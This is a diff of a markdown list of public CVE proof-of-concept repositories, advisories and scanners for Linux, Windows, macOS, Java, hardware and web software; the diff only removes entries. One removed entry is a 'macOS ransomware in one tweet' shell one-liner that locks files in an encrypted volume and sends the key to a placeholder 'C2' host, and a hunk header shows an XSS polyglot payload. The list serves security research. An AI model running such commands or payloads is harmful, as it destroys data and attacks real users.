@@ -7,7 +7,6 @@ Some CVEs PoCs repos on github or internet.
 - First, see: [Awesome CVE PoC](https://github.com/qazbnm456/awesome-cve-poc) by [qazbnm456](https://github.com/qazbnm456).
 - To search (without PoCs): [cve-search](https://github.com/cve-search/cve-search) you can use it off-line too.
 - This is a nice Wrapper:[vFeed](https://github.com/toolswatch/vFeed).
-- Automated Generation of Proofs of Vulnerability with [S2E](https://github.com/S2E/docs/blob/master/src/Tutorials/pov.rst)
 - [SecurityExploits](https://github.com/Semmle/SecurityExploits): This repository contains proof-of-concept exploits developed by the Semmle Security Research Team. We always disclose security vulnerabilities responsibly, so this repository only contains exploits for vulnerabilities which have already been fixed and publicly disclosed.
 - [Penetration_Testing_POC](https://github.com/Mr-xn/Penetration_Testing_POC): About penetration-testing python-script poc getshell csrf xss cms php-getshell domainmod-xss penetration-testing-poc csrf-webshell cobub-razor cve rce sql sql-poc poc-exp bypass oa-getshell cve-cms.
 - [Como registrar uma CVE](https://www.youtube.com/watch?v=G1mCQe8z_pA)
@@ -25,18 +24,14 @@ Some CVEs PoCs repos on github or internet.
 - SambaCry: [CVE-2017-7494](https://securelist.com/sambacry-is-coming/78674/)
 - The Stack Clash: [CVE-2017-1000364](https://blog.qualys.com/securitylabs/2017/06/19/the-stack-clash)
 - GoAhead web server: [CVE-2017-17562](https://www.elttam.com.au/blog/goahead/)
-- [New bypass and protection techniques for ASLR on Linux](http://blog.ptsecurity.com/2018/02/new-bypass-and-protection-techniques.html)
 - Linux ASLR integer overflow: Reducing stack entropy by four: [CVE-2015-1593](http://hmarco.org/bugs/linux-ASLR-integer-overflow.html)
 - Ubuntu CVES: [CVE-2017-16995](../pocs/ubuntu_CVE-2017-16995.c), [netfilter](../pocs/ubuntu_netfilter.c), [CVE-2013-1763](../pocs/ubuntu_CVE-2013-1763.c)
-- Linux Kernel Version 4.14 - 4.4 (Ubuntu && Debian): [CVE-2017-16995](https://github.com/iBearcat/CVE-2017-16995)
 - Meltdown/Spectre: [Understanding Spectre and Meltdown Vulnerability](https://miuv.blog/2018/03/20/understanding-spectre-and-meltdown-vulnerability-part-2/)
 - Linux Kernel TCP implementation vulnerable to Denial of Service: [CVE-2018-5390](https://www.kb.cert.org/vuls/id/962459)
 - Linux Kernel Vulnerability Can Lead to Privilege Escalation: Analyzing [CVE-2017-1000112](https://securingtomorrow.mcafee.com/mcafee-labs/linux-kernel-vulnerability-can-lead-to-privilege-escalation-analyzing-cve-2017-1000112/). repo: [kernel-exploits](https://github.com/xairy/kernel-exploits): A bunch of proof-of-concept exploits for the Linux kernel.
-- Malicious Command Execution via bash-completion: [CVE-2018-7738](https://blog.grimm-co.com/post/malicious-command-execution-via-bash-completion-cve-2018-7738/)
 - An integer overflow flaw was found in the Linux kernel's create_elf_tables() function: [CVE-2018-14634](https://access.redhat.com/security/cve/cve-2018-14634)
 - [This repo records all the vulnerabilities of linux software I have reproduced in my local workspace](https://github.com/VulnReproduction/LinuxFlaw)
 - [linux-kernel-exploitation](https://github.com/xairy/linux-kernel-exploitation): A bunch of links related to Linux kernel exploitation
-- [Linux Privilege Escalation – Using apt-get/apt/dpkg to abuse sudo “NOPASSWD” misconfiguration](https://lsdsecurity.com/2019/01/linux-privilege-escalation-using-apt-get-apt-dpkg-to-abuse-sudo-nopasswd-misconfiguration/)
 - [System Down](https://www.qualys.com/2019/01/09/system-down/system-down.txt): A systemd-journald exploit. Combined Exploitation of CVE-2018-16865 and CVE-2018-16866
 - [mario_baslr](https://github.com/felixwilhelm/mario_baslr): PoC for breaking hypervisor ASLR using branch target buffer collisions.
 - waitid: [CVE-2017-5123](https://github.com/nongiach/CVE/tree/master/CVE-2017-5123)
@@ -57,7 +52,6 @@ Some CVEs PoCs repos on github or internet.
 
 ## Solaris
 
-- Kernel Level Privilege Escalation in Oracle Solaris: [CVE-2018-2892](https://www.trustwave.com/Resources/SpiderLabs-Blog/CVE-2018-2892---Kernel-Level-Privilege-Escalation-in-Oracle-Solaris/)
 
 ## Windows
 
@@ -68,7 +62,6 @@ Some CVEs PoCs repos on github or internet.
   - WPAD/PAC: [aPAColypse now](https://googleprojectzero.blogspot.com.br/2017/12/apacolypse-now-exploiting-windows-10-in_18.html)
   - Meltdown/Spectre:[CVE-2017-5754,CVE-2017-5715](https://github.com/ionescu007/SpecuCheck)
   - Packager OLE: [CVE-2018-0802](https://github.com/rxwx/CVE-2018-0802)
-  - Integer Overflow: [Integer Overflow](https://github.com/k0keoyo/Dark_Composition_case_study_Integer_Overflow)
   - Hardcore corruption of my execve() vulnerability in WSL: [CVE-2018-0743](https://github.com/saaramar/execve_exploit)
   - Privilege Escalation Vulnerability in Windows Standard Collector Service: [CVE-2018-0952](https://www.atredis.com/blog/cve-2018-0952-privilege-escalation-vulnerability-in-windows-standard-collector-service)
   - [Exploit Published for Windows Task Scheduler Zero-Day](https://www.securityweek.com/exploit-published-windows-task-scheduler-zero-day). [poc](https://github.com/SandboxEscaper/randomrepo)
@@ -77,13 +70,10 @@ Some CVEs PoCs repos on github or internet.
 - [Invoke-WMILM](https://github.com/Cybereason/Invoke-WMILM): This is a PoC script for various methods to acheive authenticated remote code execution via WMI, without (at least directly) using the Win32_Process class. The type of technique is determined by the "Type" parameter.
 - Use-after-free (UAF) vulnerability: [CVE-2018-8373](https://blog.trendmicro.com/trendlabs-security-intelligence/new-cve-2018-8373-exploit-spotted/)
 - Microsoft Edge RCE: [CVE-2018-8495](https://leucosite.com/Microsoft-Edge-RCE/)
-- Device Guard/CLM bypass using MSFT_ScriptResource: [CVE-2018–8212](https://posts.specterops.io/cve-2018-8212-device-guard-clm-bypass-using-msft-scriptresource-b6cc2318e885)
 - [A PoC function to corrupt the g_amsiContext global variable in clr.dll in .NET Framework Early Access build 3694](https://gist.github.com/mattifestation/ef0132ba4ae3cc136914da32a88106b9)
 - [windows-kernel-exploits](https://github.com/SecWiki/windows-kernel-exploits): windows-kernel-exploits Windows平台提权漏洞集合
 - [docx-embeddedhtml-injection](https://github.com/thom-s/docx-embeddedhtml-injection): This PowerShell script exploits a known vulnerability in Word 2016 documents with embedded online videos by injecting HTML code into a docx file, replacing the values of all pre-existing embeddedHtml tags.
-- Root Cause of the Kernel Privilege Escalation Vulnerabilities: [CVE-2019-0808](http://blogs.360.cn/post/RootCause_CVE-2019-0808_EN.html)
 - DACL Permissions Overwrite Privilege Escalation: [CVE-2019-0841](https://krbtgt.pw/dacl-permissions-overwrite-privilege-escalation-cve-2019-0841/)
-- Scanner PoC for RDP RCE vuln: [CVE-2019-0708](https://github.com/zerosum0x0/CVE-2019-0708)
 - Exploiting the Windows Task Scheduler Through: [CVE-2019-1069](https://www.zerodayinitiative.com/blog/2019/6/11/exploiting-the-windows-task-scheduler-through-cve-2019-1069)
 - [cve-2019-0708-scan](https://github.com/major203/cve-2019-0708-scan)
 - More Than a Penetration Test: [CVE-2019–1082](https://medium.com/@bazyli.michal/more-than-a-penetration-test-cve-2019-1082-647ba2e59034).
@@ -102,7 +92,6 @@ Some CVEs PoCs repos on github or internet.
 - Zerologon exploit Test tool for: [CVE-2020-1472](https://github.com/SecuraBV/CVE-2020-1472/) [paper](https://www.secura.com/blog/zero-logon) [PoC exploit](https://github.com/dirkjanm/CVE-2020-1472/). Another tools: [ze0Dump](https://github.com/bb00/zer0dump), [SharpZeroLogon](https://github.com/nccgroup/nccfsas/) - [From Lares Labs: Defensive Guidance for ZeroLogon](https://www.lares.com/blog/from-lares-labs-defensive-guidance-for-zerologon-cve-2020-1472/), [another exploit](https://github.com/BC-SECURITY/Invoke-ZeroLogon), [A different way of abusing Zerologon (CVE-2020-1472)](https://dirkjanm.io/a-different-way-of-abusing-zerologon/) [ZeroLogon detected by Microsoft Defender for Identity](https://techcommunity.microsoft.com/t5/microsoft-365-defender/zerologon-is-now-detected-by-microsoft-defender-for-identity-cve/ba-p/1734034), [Invoke-ZeroLogon](https://github.com/BC-SECURITY/Invoke-ZeroLogon)
 - [CobaltStrike-BOF](https://github.com/Yaxser/CobaltStrike-BOF): Collection of beacon BOF written to learn windows and cobaltstrike
 - Kerberos Bronze Bit Attack – Practical Exploitation: [CVE-2020-17049](https://blog.netspi.com/cve-2020-17049-kerberos-bronze-bit-attack/)
-- Windows SMB Information Disclousure Analysis [CVE-2020-17140](https://blogs.360.cn/post/CVE-2020-17140-Analysis.html)
 - BitLocker Lockscreen bypass: [CVE-2020-1398](https://secret.club/2021/01/15/bitlocker-bypass.html)
 - Local Privilege Escalation vulnerability found in Dell SupportAssist: [CVE-2021-21518](https://twitter.com/buffaloverflow/status/1369692589193039874) [article](https://research.nccgroup.com/2021/03/10/technical-advisory-dell-supportassist-local-privilege-escalation-cve-202-21518/)
 - ProxyLogon: [CVE-2021-26855](https://github.com/hausec/ProxyLogon) [another](https://web.archive.org/web/20210310164403/https://gist.github.com/testanull/fabd8eeb46f120c4b15f8793617ca7d1)
@@ -118,25 +107,21 @@ Some CVEs PoCs repos on github or internet.
   - Pure PowerShell implementation of [CVE-2021-1675](https://twitter.com/hackerfantastic/status/1410100394492112898?s=09) Print Spooler Local Privilege Escalation (PrintNightmare): [CVE-2021-1675 - PrintNightmare LPE (PowerShell)](https://github.com/calebstewart/CVE-2021-1675)
   - Local Privilege Escalation Edition  of: [CVE-2021-1675/CVE-2021-34527](https://github.com/hlldz/CVE-2021-1675-LPE).
   - [SpoolSploit](https://github.com/BeetleChunks/SpoolSploit): A collection of Windows print spooler exploits containerized with other utilities for practical exploitation.
-  - [current understanding of the #PrintNightmare exploitability flowchart](https://twitter.com/wdormann/status/1412906574998392840/photo/1)
 - [Summer of SAM](https://isc.sans.edu/forums/diary/Summer+of+SAM+incorrect+permissions+on+Windows+1011+hives/27652/): [CVE-2021-36934](https://isc.sans.edu/forums/diary/Summer+of+SAM+Microsoft+Releases+Guidance+for+CVE202136934/27656/)
 - PoC tool to coerce Windows hosts authenticate to other machines via the MS-RPRN RPC interface. This is possible via other protocols as well: [SpoolSample](https://github.com/leechristensen/SpoolSample) [SpoolerScanner](https://github.com/vletoux/SpoolerScanner)
 - [Mitigating NTLM Relay Attacks on Active Directory Certificate Services (AD CS)](https://blog.truesec.com/2021/07/25/mitigating-ntlm-relay-attacks-on-active-directory-certificate-services-ad-cs-adv210003-kb5005413-petitpotam/) [PetitPotam](https://github.com/topotam/PetitPotam/): PoC tool to coerce Windows hosts to authenticate to other machines via MS-EFSRPC EfsRpcOpenFileRaw function.
 - [Concealed Position](https://github.com/jacob-baines/concealed_position): Bring your own print driver privilege escalation tool.
 - This Internet Explorer MSHTML remote code execution [vulnerability](https://msrc.microsoft.com/update-guide/vulnerability/CVE-2021-40444): [CVE-2021-40444](https://www.bleepingcomputer.com/news/microsoft/windows-mshtml-zero-day-defenses-bypassed-as-new-info-emerges/) [CVE-2021-40444 PoC](https://github.com/lockedbyte/CVE-2021-40444)
-- [ZDI-21-1053: Bypassing Windows Lock Screen](https://halove23.blogspot.com/2021/09/zdi-21-1053-bypassing-windows-lock.html)
 - [aad-sso-enum-brute-spray](https://github.com/treebuilder/aad-sso-enum-brute-spray): POC of SecureWorks' recent Azure Active Directory password brute-forcing vuln
 - noPOC, but almost: [#windows11 Defender bypass (worked for #meterpreter):](https://twitter.com/an0n_r0/status/1449901768947683328) (build 22000)
 - Windows Kernel Information Disclosure POC: [CVE-2021-31955](https://github.com/freeide/CVE-2021-31955-POC)
 - HTTP Protocol Stack Remote Code Execution Vulnerability: [CVE-2021-31166](https://github.com/0vercl0k/CVE-2021-31166) [yara](https://github.com/Neo23x0/signature-base/blob/master/yara/exploit_cve_2021_31166.yar)
-- [Windows User Profile Service 0day LPE](https://halove23.blogspot.com/2021/10/windows-user-profile-service-0day.html): [CVE-2021-34484](https://github.com/klinix5/ProfSvcLPE) [twit](https://twitter.com/wdormann/status/1451672354241777667)
 - Some notes about Microsoft Exchange Deserialization RCE: [CVE-2021–42321](https://peterjson.medium.com/some-notes-about-microsoft-exchange-deserialization-rce-cve-2021-42321-110d04e8852)
 - [RCE in Visual Studio Code's Remote WSL for Fun and Negative Profit](https://parsiya.net/blog/2021-12-20-rce-in-visual-studio-codes-remote-wsl-for-fun-and-negative-profit/)
 - Pachine: [CVE-2021-42278](https://github.com/ly4k/Pachine) - Python implementation for CVE-2021-42278 (Active Directory Privilege Escalation)
 - CallbackHell: Exploit for [CVE-2021-40449](https://github.com/ly4k/CallbackHell) - Win32k Elevation of Privilege Vulnerability (LPE). chinese: [CVE-2021-40449](https://mp.weixin.qq.com/s/AcFS0Yn9SDuYxFnzbBqhkQ)
 - [CVE-2021-42287/CVE-2021-42278 Weaponisation](https://exploit.ph/cve-2021-42287-cve-2021-42278-weaponisation.html) [Exploit samAccountName spoofing with Kerberos](https://cloudbrothers.info/exploit-kerberos-samaccountname-spoofing/)
 - noPac: [CVE-2021-42287/CVE-2021-42278](https://github.com/cube0x0/noPac) - Scanner & Exploiter.
-- An unpatched information disclosure in Microsoft Windows [CVE-2021-24084](https://halove23.blogspot.com/2021/06/CVE-2021-24084-Unpatched-ID.html)
 - http.sys [CVE-2022-21907](https://github.com/nu11secur1ty/Windows10Exploits/commit/2a69a39a33d78c35f47d9bc3d6bf8d0ae9301266)
 - Group Policy Folder Redirection: [CVE-2021-26887](https://decoder.cloud/2022/04/27/group-policy-folder-redirection-cve-2021-26887/)
 - Unitialized pointer free in RMSRoamingSecurity Remote Code Execution: [CVE-2022-21974](https://github.com/0vercl0k/CVE-2022-21974), [other](https://github.com/0vercl0k/CVE-2022-21971)
@@ -146,16 +131,12 @@ Some CVEs PoCs repos on github or internet.
 ## macOS/iOS
 
 - RootPiper:  [Demo/PoC](https://github.com/Shmoopi/RootPipe-Demo)  [Tester](https://github.com/sideeffect42/RootPipeTester)
-  - [Mac Privacy: Sandboxed Mac apps can record your screen at any time without you knowing](https://github.com/KrauseFx/krausefx.com/blob/master/_posts/2018-02-10-mac-privacy-sandboxed-mac-apps-can-take-screenshots.md) by [Felix Krause](https://github.com/KrauseFx)
-- [ROPLevel6 Writeup](https://github.com/shmoo419/ExploitChallengeWriteups/blob/master/ROPLevel6/Writeup.md)
-- Escaping the sandbox by misleading bluetoothd:[CVE-2018-4087](https://blog.zimperium.com/cve-2018-4087-poc-escaping-sandbox-misleading-bluetoothd)
 - [Reexport symbols for Mach-O and ELF.](https://github.com/xerub/reexport)
 - [Jailbreak for iOS 10.x 64bit devices without KTRR](https://github.com/tihmstar/doubleH3lix)
 - MS Office 2016 for Mac Privilege Escalation via a Legacy Package: [CVE-2018–8412](https://medium.com/0xcc/cve-2018-8412-ms-office-2016-for-mac-privilege-escalation-via-a-legacy-package-7fccdbf71d9b)
 - blanket: Mach port replacement vulnerability in launchd on iOS 11.2.6 leading to sandbox escape, privilege escalation, and codesigning bypass ([CVE-2018-4280](https://github.com/bazad/blanket))
 - brokentooth: POC for [CVE-2018-4327](https://github.com/omerporze/brokentooth)
 - Kernel RCE caused by buffer overflow in Apple's ICMP packet-handling code: [CVE-2018-4407](https://lgtm.com/blog/apple_xnu_icmp_error_CVE-2018-4407)
-- [Offensive testing to make Dropbox (and the world) a safer place](https://blogs.dropbox.com/tech/2018/11/offensive-testing-to-make-dropbox-and-the-world-a-safer-place/)
 - [WebKit-RegEx-Exploit](https://github.com/LinusHenze/WebKit-RegEx-Exploit): Safari 12.1.1
 - [Chaos iOS](https://github.com/GeoSn0w/Chaos): < 12.1.2 PoC by @S0rryMyBad since he posted it as a photo rather than a source code. Also cleaned up.
 - [powerd](https://github.com/0x36/powend) exploit : Sandbox escape to root for Apple iOS < 12.2 on A11 devices
@@ -164,13 +145,10 @@ Some CVEs PoCs repos on github or internet.
 - [CVE-2020-9934](https://github.com/mattshockl/CVE-2020-9934)
 - [Stealing local files using Safari Web Share API](https://blog.redteam.pl/2020/08/stealing-local-files-using-safari-web.html) [PoC](https://overflow.pl/webshare/poc1.html)
 - xnu local privilege escalation via [os x 10.10.5 kernel local privilege escalation](https://github.com/kpwn/tpwn)
-- [MacOS Ransomware in one tweet](https://twitter.com/lordx64/status/1314614366361264130):
 
   ```sh
-  sh -c 'p=$(head -n 1024 /dev/urandom | strings| grep -o "[[:alnum:]]" | head -n 64| tr -d "\n"); diskutil apfs addVolume disk1 APFS x -passphrase "$p"; rsync -zvh --remove-source-files ~/exfil/* /Volumes/x; diskutil umount x; curl -0 http://C2/"$p"'
   ```
 
-- [Don't Share Your $HOME with Untrusted Guests](https://zerodayengineering.com/blog/dont-share-your-home.html). [PoC](https://github.com/badd1e/Proof-of-Concept/tree/main/prl_not0day): This proof-of-concept demonstrates a trivial no-bug, by-design virtual machine guest-to-host escape with full arbitrary code execution on the current version of Parallels Desktop for Mac.
 - [Patch Gapping a Safari Type Confusion](https://blog.theori.io/research/webkit-type-confusion/)
 - [WebContent->EL1 LPE: OOBR in AppleCLCD / IOMobileFrameBuffer](https://saaramar.github.io/IOMobileFrameBuffer_LPE_POC/): [CVE-2021-30807](https://github.com/saaramar/IOMobileFrameBuffer_LPE_POC)
 
@@ -186,14 +164,12 @@ Some CVEs PoCs repos on github or internet.
 
 - Spring Data Commons: [CVE-2018-1273](https://gist.github.com/matthiaskaiser/bfb274222c009b3570ab26436dc8799e)
 - Log4Shell Shitshow:
-  - Log4j 2 Vulnerability Analysis: [CVE-2021-44228](https://www.randori.com/blog/cve-2021-44228/)
   - [log4j-scan](https://github.com/fullhunt/log4j-scan): A fully automated, accurate, and extensive scanner for finding log4j RCE CVE-2021-44228.
   - [Log4j-RCE-Scanner](https://github.com/adilsoybali/): Log4j-RCE-Scanner - Remote command execution vulnerability scanner for Log4j.
   - [CVE-2021-44228-Log4Shell-Hashes](https://github.com/mubix/CVE-2021-44228-Log4Shell-Hashes)
   - [Apache Log4j RCE Attempts](https://gist.github.com/gnremy/c546c7911d5f876f263309d7161a7217)
   - [CVE-2021-44228-PoC-log4j-bypass-words](https://github.com/Puliczek/CVE-2021-44228-PoC-log4j-bypass-words): CVE-2021-44228 - LOG4J Java exploit - A trick to bypass words blocking patches.
   - Log4shell vulnerabilities: [CVE-2021-44228, CVE-2021-45046, CVE-2021-4104, CVE-2021-45105](https://github.com/NCSC-NL/log4shell): Operational information regarding the log4shell vulnerabilities in the Log4j logging library.
-  - [Log4j Vulnerability Tester](https://log4j-tester.trendmicro.com/): This web-based tool can help identify server applications that may be affected by the Log4Shell (CVE-2021-44228, CVE-2021-45046) vulnerability.
   - [Log4Shell-IOCs](https://github.com/curated-intel/Log4Shell-IOCs): A collection of intelligence about Log4Shell and its exploitation activity.
   - [Log4Shell MindMaps](https://twitter.com/Dick_Reverse/status/1471957167213318149/photo/1), [repo](https://github.com/DickReverse/InfosecMindmaps)
   - [JNDI-Exploit-Kit](https://github.com/pimps/JNDI-Exploit-Kit): A modified version of the great JNDI-Injection-Exploit created by @welk1n. This tool can be used to start an HTTP Server, RMI Server and LDAP Server to exploit java web apps vulnerable to JNDI Injection）
@@ -218,7 +194,6 @@ Some CVEs PoCs repos on github or internet.
 
 - Spectre: [CVE-2017-5753,CVE-2017-5715](https://spectreattack.com/)
 - Meltdown: [CVE-2017-5754](https://meltdownattack.com/)
-- Cyberus: [Meltdown](http://blog.cyberus-technology.de/posts/2018-01-03-meltdown.html)
 - L1 Terminal Fault: [CVE-2018-3615/CVE-2018-3620/CVE-2018-3646/INTEL-SA-00161](https://software.intel.com/security-software-guidance/software-guidance/l1-terminal-fault)
 - [TPM—Fail](http://tpm.fail/): TPM meets Timing and Lattice Attacks. [TPM-FAIL vulnerabilities impact TPM chips in desktops, laptops, servers](https://www.zdnet.com/article/tpm-fail-vulnerabilities-impact-tpm-chips-in-desktops-laptops-servers/), [github](https://github.com/VernamLab/TPM-Fail).
 - Hundreds Of Millions Of Dell Computers At Risk Due to Multiple BIOS Driver Privilege Escalation Flaws: [CVE-2021-21551](https://labs.sentinelone.com/cve-2021-21551-hundreds-of-millions-of-dell-computers-at-risk-due-to-multiple-bios-driver-privilege-escalation-flaws/)
@@ -284,18 +259,14 @@ Some CVEs PoCs repos on github or internet.
 - WebLogic Exploit: [CVE-2017-10271](https://github.com/c0mmand3rOpSec/CVE-2017-10271)
 - [Weblogic RCE by only one GET request — CVE-2020–14882 Analysis](https://testbnull.medium.com/weblogic-rce-by-only-one-get-request-cve-2020-14882-analysis-6e4b09981dbf)
 - Talos Vulnerability Deep Dive: Sophos HitmanPro.Alert vulnerability -  [CVE-2018-3971](https://blog.talosintelligence.com/2018/11/TALOS-2018-0636.html)
-- [JPEG [JAY-peg]](https://github.com/corkami/docs/blob/master/images/jpeg.md), some pocs [JPEG PoCs](https://github.com/corkami/pocs/blob/master/images/jpg/README.md)
 - Kubernets: [CVE-2018-1002105](https://github.com/evict/poc_CVE-2018-1002105)
 - QEMU: vga: OOB read access during display update: [CVE-2017-13672](https://twitter.com/David3141593/status/903284919803277312),
-- QEMU VM Escape: [CVE-2019-14378](https://blog.bi0s.in/2019/08/24/Pwn/VM-Escape/2019-07-29-qemu-vm-escape-cve-2019-14378/)
-- Exploiting LaTeX with [CVE-2018-17407](http://nickroessler.com/latex-cve-2018-17407/)
 - GitHub Desktop RCE (OSX)[H1-702 2018](https://pwning.re/2018/12/04/github-desktop-rce/), [poc](https://github.com/0xACB/github-desktop-poc/)
 - [unprivileged users with UID > INT_MAX can successfully execute any systemctl command (#74)](https://gitlab.freedesktop.org/polkit/polkit/issues/74)
 - GitLab CE/EE affecting all versions starting from 11.9.: [CVE-2021-22205](https://github.com/Al1ex/CVE-2021-22205)
 - Authenticated RCE in [Polycom Trio 8800](http://unkl4b.github.io/Authenticated-RCE-in-Polycom-Trio-8800-pt-1/), pt.1
 - Tenable Research Advisory: Zoom Unauthorized Command Execution - [CVE-2018-15715](https://www.tenable.com/blog/tenable-research-advisory-zoom-unauthorized-command-execution-cve-2018-15715)
 - [Crash Chrome 70 with the SQLite Magellan bug](https://worthdoingbadly.com/sqlitebug/) [code](https://github.com/zhuowei/worthdoingbadly.com/blob/master/_posts/2018-12-14-sqlitebug.html)
-- From vulnerability report to a crafted packet using instrumentation: [CVE-2018-4013](https://invictus1306.github.io/vulnerabilitis/2018/12/29/functrace.html)
 - PoC for Foxit Reader: [CVE-2018-14442](https://github.com/payatu/CVE-2018-14442)
 - Social Network Tabs Wordpress Plugin Vulnerability: [CVE-2018-20555](https://github.com/fs0c131y/CVE-2018-20555)
 - [700,000 WordPress Users Affected by Zero-Day Vulnerability in File Manager Plugin](https://www.wordfence.com/blog/2020/09/700000-wordpress-users-affected-by-zero-day-vulnerability-in-file-manager-plugin/)
@@ -304,14 +275,11 @@ Some CVEs PoCs repos on github or internet.
 - Chrome:
   - [CVE-2019-5782](https://github.com/vngkv123/aSiagaming)
   - [CVE-2019-5786](https://github.com/exodusintel/CVE-2019-5786): FileReader Exploit
-  - [CVE-2019-13054](https://github.com/mame82/munifying-web): The page utilizes the new WebHID API to extract AES encryption keys from vulnerable dongles. [PoC Page](https://mame82.github.io/munifying-web/)
-  - [chrome 0day](https://github.com/r4j0x00/exploits/tree/master/chrome-0day) [r4j0x00](https://twitter.com/r4j0x00/status/1381643526010597380)
   - ELECTRIC CHROME: [CVE-2020-6418](https://leethax0.rs/2021/04/ElectricChrome/) on Tesla Model 3.
   - [Analysis of Chromium issue 1196683, 1195777](https://iamelli0t.github.io/2021/04/20/Chromium-Issue-1196683-1195777.html)
 - [Google Books X-Hacking](https://medium.com/@terjanq/google-books-x-hacking-29c249862f19)
 - Ruby on Rails: File Content Disclosure on Rails - [CVE-2019-5418](https://github.com/mpgn/CVE-2019-5418)
 - Libreoffice - Remote Code Execution via Macro/Event execution: [CVE-2018-16858](https://insert-script.blogspot.com/2019/02/libreoffice-cve-2018-16858-remote-code.html)
-- Signal IDN homograph attack: [CVE-2019-9970](https://wildfire.blazeinfosec.com/security-advisory-signal-idn-homograph-attack-2/).
 - [Grandstream Exploits](https://github.com/scarvell/grandstream_exploits): Grandstream Exploits
 - Apache HTTPD Root Privilege Escalation - CARPE (DIEM): [CVE-2019-0211](https://cfreal.github.io/carpe-diem-cve-2019-0211-apache-local-root.html), [github](https://github.com/cfreal/exploits/tree/master/CVE-2019-0211-apache)
 - Apache <= 2.4.48 - Mod_Proxy SSRF: [CVE-2021-40438](https://github.com/projectdiscovery/nuclei-templates/blob/master/cves/2021/CVE-2021-40438.yaml)
@@ -341,28 +309,16 @@ javascript:"/*'/*`/*--><html \" onmouseover=/*&lt;svg/*/onload=alert()//>
 - PandoraFMS v7.0NG authenticated Remote Code Execution: [CVE-2019-20224](https://shells.systems/pandorafms-v7-0ng-authenticated-remote-code-execution-cve-2019-20224/)
 - First Active Attack Exploiting [CVE-2019-2215](https://blog.trendmicro.com/trendlabs-security-intelligence/first-active-attack-exploiting-cve-2019-2215-found-on-google-play-linked-to-sidewinder-apt-group/) Found on Google Play, Linked to SideWinder APT Group
 - Mikrotik Winbox: [CVE-2018-14847](https://github.com/BigNerd95/WinboxExploit) [metasploit 45578](https://www.exploit-db.com/exploits/45578)
-- [MkCheck](https://github.com/s1l3nt78/MkCheck): Script to check MikroTik Routers the WinBox Authentication Bypass Disclosure & RouterOS Jailbreak vulnerabilities
 - [Jenkins Security Advisory 2020-08-17](https://www.jenkins.io/security/advisory/2020-08-17/)/[CVE-2019-17638: Operation on a Resource after Expiration or Release in Jetty Server](https://github.com/advisories/GHSA-x3rh-m7vp-35f2) [on hacker news](https://thehackernews.com/2020/08/jenkins-server-vulnerability.html)
 - Some [PoCs](https://github.com/CCob/PoC) about: CVE-2020-8207 and CVE-2020-8324.
-- [Richsploit](https://github.com/redtimmy/Richsploit): [One tool to exploit all versions of RichFaces ever released](https://www.redtimmy.com/java-hacking/richsploit-one-tool-to-exploit-all-versions-of-richfaces-ever-released/) [CVE-2018-14667](https://github.com/syriusbughunt/CVE-2018-14667)
 - Forget Your Perimeter - RCE in Pulse Connect Secure: [CVE-2020-8218](https://www.gosecure.net/blog/2020/08/26/forget-your-perimeter-rce-in-pulse-connect-secure/).
 - [Pulse Connect Secure Samba buffer overflow](https://www.kb.cert.org/vuls/id/667933): [cve- 2021-22908](https://github.com/CERTCC/PoC-Exploits/tree/master/cve-2021-22908)
 - some Starlabs [CVES](https://twitter.com/starlabs_sg/status/1299886166406127617):
-  - [CVE-2020-2674](https://starlabs.sg/advisories/20-2674/)
-  - [CVE-2020-2682](https://starlabs.sg/advisories/20-2682/)
-  - [CVE-2020-2575](https://starlabs.sg/advisories/20-2575/)
-  - [CVE-2020-2748](https://starlabs.sg/advisories/20-2748/)
-  - [CVE-2020-2758](https://starlabs.sg/advisories/20-2758/)
-  - [CVE-2020-2894](https://starlabs.sg/advisories/20-2894/)
-  - [CVE-2020-3800](https://starlabs.sg/advisories/20-3800/)
-  - [CVE-2020-3801](https://starlabs.sg/advisories/20-3801/)
-  - [CVE-2020-10907](https://starlabs.sg/advisories/20-10907/)
 - [The Route to Root: Container Escape Using Kernel Exploitation](https://www.cyberark.com/resources/threat-research-blog/the-route-to-root-container-escape-using-kernel-exploitation)
 - [cve-scanner-exploiting-pocs](https://github.com/gmatuz/cve-scanner-exploiting-pocs): Collection of ideas and specific exploits against Docker CVE scanners
 - [Docker Escape Tool](https://github.com/PercussiveElbow/docker-escape-tool): Tool to test if you're in a Docker container and attempt simple breakouts
 - [AT-TFTP_Long_Filename](https://github.com/Re4son/AT-TFTP_Long_Filename): Exploits a stack buffer overflow in AT-TFTP v1.9, by sending a request (get/write) for an overly long file name.
 - [The Anatomy of a Bug Door: Dissecting Two D-Link Router Authentication Bypasses](https://www.zerodayinitiative.com/blog/2020/9/30/the-anatomy-of-a-bug-door-dissecting-two-d-link-router-authentication-bypasses), CVEs CVE-2020-8863 and CVE-2020-8864. [dsp-w215-hnap](https://github.com/bikerp/dsp-w215-hnap): Tool for reading data from D-Link DSP-W215 Smart Plug
-- [An Exercise in Practical Container Escapology](https://capsule8.com/blog/practical-container-escape-exercise/)
 - [VMware vCenter 6.5u1](https://twitter.com/ptswarm/status/1316016337550938122)
 - The vSphere Client (HTML5) contains a remote code execution vulnerability due to lack of input validation in the Virtual SAN Health Check plug-in which is enabled by default in vCenter Server: [CVE-2021-21985](https://github.com/alt3kx/CVE-2021-21985_PoC)
 - VMware vCenter Server: [CVE-2021-21985](https://github.com/alt3kx/CVE-2021-21985_PoC)
@@ -378,14 +334,11 @@ javascript:"/*'/*`/*--><html \" onmouseover=/*&lt;svg/*/onload=alert()//>
 - [FortiWeb CVE](https://twitter.com/ptswarm/status/1346806951326396416)
 - [Use-After-Free IE Vulnerability](https://www.trendmicro.com/en_us/research/20/k/cve-2020-17053-use-after-free-ie-vulnerability.html): CVE-2020-17053
 - Cisco ASA: [CVE-2020-3452](https://github.com/cygenta/CVE-2020-3452)
-- github cli: [CVE-2020-26233](https://blog.blazeinfosec.com/attack-of-the-clones-2-git-command-client-remote-code-execution-strikes-back/)
 - [ECOSPLOITS](https://github.com/ecos-wtf/ecosploits): Bunch of exploits for eCOS.
 - Advisory X41-2021-002: nginx DNS Resolver Off-by-One Heap Write Vulnerability: [CVE-2021-23017](https://x41-dsec.de/lab/advisories/x41-2021-002-nginx-resolver-copy/)
 - F5 BIG-IQ: [CVE-2021-22986](https://github.com/Al1ex/CVE-2021-22986)
 - Pulse Connect Secure: [CVE-2021-22937](https://research.nccgroup.com/2021/08/05/technical-advisory-pulse-connect-secure-rce-via-uncontrolled-archive-extraction-cve-2021-22937-patch-bypass/)
 - Dahua cameras: [CVE-2021-33044 and CVE-2021-33045](https://github.com/bp2008/DahuaLoginBypass)
